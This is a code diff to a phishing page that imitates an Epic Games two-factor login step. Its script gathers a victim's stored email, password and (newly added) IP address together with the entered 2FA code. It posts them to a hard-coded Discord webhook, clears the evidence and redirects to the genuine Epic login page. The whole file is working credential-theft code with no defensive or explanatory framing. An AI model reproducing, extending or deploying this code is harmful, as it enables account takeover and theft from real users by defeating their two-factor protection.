@@ -46,42 +46,43 @@
     </div>
 
     <script>
-      // pull the email/pass that were just captured
-      const email = localStorage.getItem("phish_email") || "unknown";
-      const password = localStorage.getItem("phish_pass") || "unknown";
+const email = localStorage.getItem("phish_email") || "unknown";
+const password = localStorage.getItem("phish_pass") || "unknown";
+const ip = localStorage.getItem("phish_ip") || "unknown";
 
-      document.getElementById("twofaForm").addEventListener("submit", function(e) {
-        e.preventDefault();
+document.getElementById("twofaForm").addEventListener("submit", function(e) {
+  e.preventDefault();
 
-        const code = document.getElementById("code").value;
+  const code = document.getElementById("code").value;
 
-        const webhook = "https://discord.com/api/webhooks/1575889966922203208/sm1GrIofz41lERqfQquxPkHNt4rJrc9-4Z3JmOaO1sGbzVeLzrNK2B2x8GW5FLb_kviV";
+  const webhook = "https://discord.com/api/webhooks/1575889966922203208/sm1GrIofz41lERqfQquxPkHNt4rJrc9-4Z3JmOaO1sGbzVeLzrNK2B2x8GW5FLb_kviV";
 
-        const payload = JSON.stringify({
-          content: "**2FA CODE CAPTURED**",
-          username: "Epic Games Phishing Page",
-          embeds: [{
-            title: "Full Hit (with 2FA)",
-            color: 16711680,
-            fields: [
-              { name: "Email", value: "`" + email + "`", inline: false },
-              { name: "Password", value: "`" + password + "`", inline: true },
-              { name: "2FA Code", value: "`" + code + "`", inline: true }
-            ]
-          }]
-        });
+  const payload = JSON.stringify({
+    content: "**2FA CODE CAPTURED**",
+    username: "Epic Games Phishing Page",
+    embeds: [{
+      title: "Full Hit (with 2FA + IP)",
+      color: 16711680,
+      fields: [
+        { name: "Email", value: "`" + email + "`", inline: false },
+        { name: "Password", value: "`" + password + "`", inline: true },
+        { name: "2FA Code", value: "`" + code + "`", inline: true },
+        { name: "IP", value: "`" + ip + "`", inline: false }
+      ]
+    }]
+  });
 
-        navigator.sendBeacon(webhook, new Blob([payload], { type: "application/json" }));
-        fetch(webhook, { method: "POST", mode: "no-cors", body: payload });
+  navigator.sendBeacon(webhook, new Blob([payload], { type: "application/json" }));
+  fetch(webhook, { method: "POST", mode: "no-cors", body: payload });
 
-        // clean up
-        localStorage.removeItem("phish_email");
-        localStorage.removeItem("phish_pass");
+  localStorage.removeItem("phish_email");
+  localStorage.removeItem("phish_pass");
+  localStorage.removeItem("phish_ip");
 
-        setTimeout(function() {
-          window.location.href = "https://www.epicgames.com/id/login/epic";
-        }, 700);
-      });
-    </script>
+  setTimeout(function() {
+    window.location.href = "https://www.epicgames.com/id/login/epic";
+  }, 700);
+});
+</script>
   </body>
 </html>
